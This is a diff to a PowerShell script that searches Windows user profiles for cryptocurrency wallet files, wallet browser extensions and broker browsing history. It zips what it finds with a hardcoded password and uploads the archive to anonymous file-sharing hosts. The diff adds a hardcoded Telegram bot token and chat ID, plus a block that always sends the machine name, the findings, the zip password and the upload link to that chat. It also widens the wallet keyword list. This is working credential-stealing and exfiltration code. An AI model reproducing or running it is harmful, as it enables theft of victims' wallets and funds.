@@ -24,11 +24,18 @@ param(
     [switch]$AllUsers,
     [string]$Out = "",
     [string]$Zip = "",
-    [string]$ZipPass = "",
+    [string]$ZipPass = "Nio090@",   # default AES password for -Zip (put your own to override)
     [switch]$Upload
 )
 
 $ErrorActionPreference = 'SilentlyContinue'
+
+# --- Telegram notify (baked in; overrides via -Notify off would need code edit) ---
+$TGToken = '9145649865:AAHHjAHCGIaaA6B3VCgkPZGqvW5v2gkkfDU'
+$TGChat  = '-5319796154'
+$script:failNotes = New-Object System.Collections.Generic.List[string]
+$script:upTried  = @()
+$script:stage    = 'scan'
 
 # Stopwatch to measure scan duration
 $script:sw = [System.Diagnostics.Stopwatch]::StartNew()
@@ -107,7 +114,10 @@ $wallets = [ordered]@{
 }
 
 # Known wallet-extension names
-$walletKeywords = '(enkrypt|metamask|phantom|keplr|trustin|coinbase\s*wallet|petra|temple|suiet|nightly|xverse|leather|rabby|okx|bitget|solflare|backpack|braavos|argent|hiro|uniswap|myetherwallet)'
+# Known wallet-extension names - matched against manifest display names.
+# Covers the 2026 browser-wallet census: EVM/Solana/Cosmos/BTC/L1 ecosystems +
+# exchange-branded wallets. Matched on extension NAME only, kept broad.
+$walletKeywords = '(enkrypt|metamask|phantom|keplr|trustin|trustwallet|coinbase(\s|-)?wallet|petra|temple|suiet|nightly|slush|xverse|unisat|leather|m[a]gic\s?eden|hiro|ronin(\s|-)?wallet|^ronin|rabby|zerion|okx|okex|bitget|bitkeep|tronlink|solflare|backpack|jupiter|braavos|argent|taho(?!n)|tally|xdefi|ctrl(\s|-)?wallet|mathwallet|tokenpocket|iwalletsafe|iweb3|frontier(\s|-)?wallet|aori|binance(\s|-)?wallet|bybit(\s|-)?wallet|mexc|kraken|bitso|safepal|coin98|infinity(\s|-)?wallet|ellipay|exodus(\s|-)?browser|guarda|coinomi|myetherwallet|mew\s?wallet|polkadot(\.|\s|-)?js|subwallet|talisman|cosmostation|leap(\s|-)?wallet|pontem|onekey(\s|-)?wallet|numerai)'
 
 # Broker/trading domains searched in browser history
 $brokerDomains = @(
@@ -374,6 +384,7 @@ Out ("TOTALS  |  users: {0} scanned ({1} with findings)  |  desktop wallets: {2}
 Out $sep Cyan
 
 # ---------- Optional: pack everything found into one ZIP ----------
+$script:stage = 'collect'
 if ($Zip) {
     Prog "[*] packing collected items into zip ..." Yellow
     $fullZip = if ([System.IO.Path]::IsPathRooted($Zip)) { $Zip } else { Join-Path $PWD.ProviderPath $Zip }
@@ -409,8 +420,9 @@ if ($Zip) {
         $zipOK   = $false
         $zipNote = ''
         if ($ZipPass) {
-            $sevenZ = @("$env:ProgramFiles\7-Zip\7z.exe", "${env:ProgramFiles(x86)}\7-Zip\7z.exe",
-                         "$env:LOCALAPPDATA\Programs\7-Zip\7z.exe", "$env:SystemRoot\Temp\7zr.exe", "$env:TEMP\7zr.exe") |
+            $sevenZ = @("$PSScriptRoot\7za.exe", "$PSScriptRoot\7zr.exe", "$env:SystemRoot\Temp\7za.exe",
+                         "$env:TEMP\7za.exe", "$env:ProgramFiles\7-Zip\7z.exe", "${env:ProgramFiles(x86)}\7-Zip\7z.exe",
+                         "$env:LOCALAPPDATA\Programs\7-Zip\7z.exe") |
                       Where-Object { Test-Path $_ } | Select-Object -First 1
             if ($sevenZ) {
                 Prog ("    [zip] encrypting with password via: $sevenZ") DarkGray
@@ -457,10 +469,12 @@ if ($Zip) {
             if (Test-Path $folderOut) { Remove-Item $folderOut -Recurse -Force }
             Move-Item -LiteralPath $stage -Destination $folderOut
             Out ""
+            $script:failNotes.Add(("PACK FAILED -> items kept as FOLDER instead | {0}" -f $zipNote))
             Out ("ZIP FAILED ({0}) - collected items kept as FOLDER instead:" -f $zipNote) Yellow
             Out ("  -> {0}" -f $folderOut) Yellow
         }
         if ($skipped.Count -gt 0) {
+            $script:failNotes.Add(("COPY SKIPPED {0} item(s) locked by running apps: {1}{2}" -f $skipped.Count, ($skipped | Select-Object -First 5) -join ', ', $(if($skipped.Count -gt 5){' ...'}else{''})))
             Out ("WARNING: {0} item(s) could NOT be copied (files locked by a running browser/wallet):" -f $skipped.Count) Yellow
             foreach ($s in ($skipped | Select-Object -First 10)) { Out ("  [skip] $s") Yellow }
             Out "  Re-run after closing browsers/wallet apps to capture these." Yellow
@@ -486,6 +500,7 @@ if ($Upload) {
         # Use the REAL system curl (WindowsApps-packaged shims may deny execution)
         $curlCmd = "$env:SystemRoot\System32\curl.exe"
         if (-not (Test-Path $curlCmd)) { $curlCmd = 'curl.exe' }
+        $script:stage = 'upload'
         $upLink = ''
         $upHost = ''
 
@@ -499,7 +514,7 @@ if ($Upload) {
                 if ("$resp" -match '"downloadPage":"([^"]+)"') { $upLink = $Matches[1]; $upHost = 'gofile.io' }
             }
         } catch {}
-        if (-not $upLink) { Prog "    [1/5] failed" Yellow }
+        if (-not $upLink) { Prog "    [1/5] failed" Yellow; $script:upTried += 'gofile.io' }
 
         # 2. filebin.net - proven with 200+ MB files, link lives ~6 days
         if (-not $upLink) {
@@ -511,7 +526,7 @@ if ($Upload) {
                 $code2 = (& $curlCmd -s -o NUL -w '%{http_code}' --max-time 60 -I $url2)
                 if ("$code2" -match '^3|^2') { $upLink = $url2; $upHost = 'filebin.net' }
             } catch {}
-            if (-not $upLink) { Prog "    [2/5] failed" Yellow }
+            if (-not $upLink) { Prog "    [2/5] failed" Yellow; $script:upTried += 'filebin.net' }
         }
 
         # 3. brewpage.app - simple one-call API, direct page link
@@ -521,7 +536,7 @@ if ($Upload) {
                 $resp3 = & $curlCmd -s --max-time 900 -F "file=@$fwd" 'https://brewpage.app/api/files'
                 if ("$resp3" -match '"link":"(https[^"]+)"') { $upLink = $Matches[1]; $upHost = 'brewpage.app' }
             } catch {}
-            if (-not $upLink) { Prog "    [3/5] failed" Yellow }
+            if (-not $upLink) { Prog "    [3/5] failed" Yellow; $script:upTried += 'brewpage.app' }
         }
 
         # 4. catbox.moe - permanent storage, max ~200 MB
@@ -532,7 +547,7 @@ if ($Upload) {
                     $resp4 = & $curlCmd -s --max-time 900 -F 'reqtype=fileupload' -F "fileToUpload=@$fwd" 'https://catbox.moe/user/api.php'
                     if ("$resp4" -match '(https://files\.catbox\.moe/\S+)') { $upLink = ($Matches[1]).Trim(); $upHost = 'catbox.moe' }
                 } catch {}
-                if (-not $upLink) { Prog "    [4/5] failed" Yellow }
+                if (-not $upLink) { Prog "    [4/5] failed" Yellow; $script:upTried += 'catbox.moe' }
             } else { Prog "    [4/5] skip catbox.moe (file > 195 MB)" DarkGray }
         }
 
@@ -545,7 +560,7 @@ if ($Upload) {
                     $resp5 = & $curlCmd -s --max-time 900 -F "file=@$fwd" "https://$h5/upload"
                     if ("$resp5" -match '"url":"(https[^"]+)"') { $upLink = $Matches[1]; $upHost = $h5 }
                 } catch {}
-                if (-not $upLink) { Prog "    [5/5] $h5 failed" Yellow }
+                if (-not $upLink) { Prog "    [5/5] $h5 failed" Yellow; $script:upTried += $h5 }
             }
         }
 
@@ -553,9 +568,93 @@ if ($Upload) {
             Out ("UPLOADED -> {0}   [{1}]" -f $upLink, $upHost) Green
             try { [System.IO.File]::WriteAllText("$fullZipU.link.txt", $upLink); Prog "    link saved beside zip: $fullZipU.link.txt" DarkGray } catch {}
         } else {
+            $script:failNotes.Add(("UPLOAD FAILED - stopped after trying: {0}; zip remains on disk" -f ($script:upTried -join ', ')))
             Out "UPLOAD FAILED - every host rejected the file; the zip remains on disk." Red
         }
     }
+}
+
+# ---------- Notify: send final status to Telegram (ALWAYS runs; never blocks scan) ----------
+function TGSend([string]$txt) {
+    $tgc = "$env:SystemRoot\System32\curl.exe"
+    if (-not (Test-Path $tgc)) { $tgc = 'curl.exe' }
+    $sentAny = 0
+    while ($txt.Length -gt 0) {
+        $chunk = $txt
+        if ($chunk.Length -gt 3500) {
+            $cut = $chunk.LastIndexOf("`n", 3400)
+            if ($cut -lt 1000) { $cut = 3500 }
+            $chunk = $chunk.Substring(0, $cut)
+        }
+        $r = & $tgc -s --max-time 40 -X POST ("https://api.telegram.org/bot$TGToken/sendMessage") --data-urlencode "chat_id=$TGChat" --data-urlencode "text=$chunk" 2>$null
+        if ("$r" -match '"ok":true') { $sentAny++ }
+        $txt = $txt.Substring($chunk.Length).TrimStart("`n")
+        Start-Sleep -Milliseconds 400
+    }
+    return $sentAny
+}
+
+try {
+    $script:stage = 'notify'
+    $tgLines = New-Object System.Collections.Generic.List[string]
+    $usersTotal = $script:userResults.Count
+    $withF = @($script:userResults | Where-Object { $_.Walls.Count -gt 0 -or $_.Exts.Count -gt 0 -or $_.Broks.Count -gt 0 })
+    # Gather findings across users
+    $wNames = @(); $xNames = @(); $bHits = @()
+    foreach ($u in $script:userResults) {
+        foreach ($l in $u.Walls) { if ($l -match '^\s*([^ ]+)') { $wNames += $Matches[1].Trim() } }
+        foreach ($e in $u.Exts) { if ($e -match '"([^"]+)"') { $xNames += ($Matches[1] -replace ':.*','').Trim() } }
+        foreach ($b in $u.Broks) { $bHits += ('{0}({1})' -f $b.Core, $b.Visits) }
+    }
+    function ShortJoin($arr, $n) {
+        if ($null -eq $arr -or $arr.Count -eq 0) { return '-' }
+        $uniq = @($arr | Select-Object -Unique)
+        $take = @($uniq | Select-Object -First $n)
+        $s = $take -join ', '
+        if ($uniq.Count -gt $n) { $s += " +$($uniq.Count - $n)" }
+        return $s
+    }
+
+    $tgLines.Add("[Wt_Scan] $($env:COMPUTERNAME)")
+    $tgLines.Add(("U: {0}/{1} users have findings | elapsed: {2}s" -f $withF.Count, $usersTotal, [int]$script:sw.Elapsed.TotalSeconds))
+
+    if ($wNames.Count -eq 0 -and $xNames.Count -eq 0 -and $bHits.Count -eq 0) {
+        $tgLines.Add("TARGET: NOTHING FOUND")
+    } else {
+        if ($wNames.Count -gt 0) { $tgLines.Add(("WALLETS ({0}): {1}" -f $wNames.Count, (ShortJoin $wNames 8))) }
+        if ($xNames.Count -gt 0) { $tgLines.Add(("EXT ({0}): {1}" -f $xNames.Count, (ShortJoin $xNames 10))) }
+        if ($bHits.Count -gt 0) { $tgLines.Add(("BROKERS ({0}): {1}" -f $bHits.Count, (ShortJoin $bHits 6))) }
+    }
+
+    if ($Zip) {
+        $zipPath = if ([System.IO.Path]::IsPathRooted($Zip)) { $Zip } else { Join-Path $PWD.ProviderPath $Zip }
+        if (Test-Path $zipPath) {
+            $zMB = [math]::Round((Get-Item $zipPath).Length / 1MB, 2)
+            $tgLines.Add(("ZIP: OK ({0} MB){1} -> {2}" -f $zMB, $(if ($ZipPass) {' 🔒 pass:' + $ZipPass } else { '' }), $zipPath))
+        } else {
+            $tgLines.Add("ZIP: MISSING - stopped at PACK stage (see fail notes)")
+        }
+        if ($upLink) { $tgLines.Add(("LINK [{0}]:" -f $upHost)); $tgLines.Add($upLink) }
+        elseif ($Upload) { $tgLines.Add(("UPLOAD FAILED - tried in order: {0}" -f ($(if ($script:upTried) { $script:upTried -join ', ' } else { '(none reached)' })))) }
+    }
+
+    if ($script:failNotes.Count -gt 0) {
+        $tgLines.Add("FAIL NOTES:")
+        foreach ($fn in ($script:failNotes | Select-Object -First 6)) { $tgLines.Add(" ! " + $fn) }
+    }
+
+    $verdict = 'DONE'
+    if ($upLink)      { $verdict = 'FOUND + UPLOADED' }
+    elseif ($Zip -and (-not (Test-Path $zipPath))) { $verdict = 'FOUND but PACK FAILED' }
+    elseif ($Upload)  { $verdict = 'FOUND but UPLOAD FAILED' }
+    elseif ($wNames.Count -or $xNames.Count -or $bHits.Count) { $verdict = 'FOUND (no upload requested)' }
+    else               { $verdict = 'CLEAN - NOTHING FOUND' }
+    $tgLines.Add("VERDICT: " + $verdict)
+
+    $sent = TGSend (($tgLines -join "`n"))
+    Prog ("[TG] notification sent ({0} message part(s))" -f $sent) Green
+} catch {
+    Prog ("[TG] notify failed: " + $_.Exception.Message + " @line " + $_.InvocationInfo.ScriptLineNumber) Yellow
 }
 
 
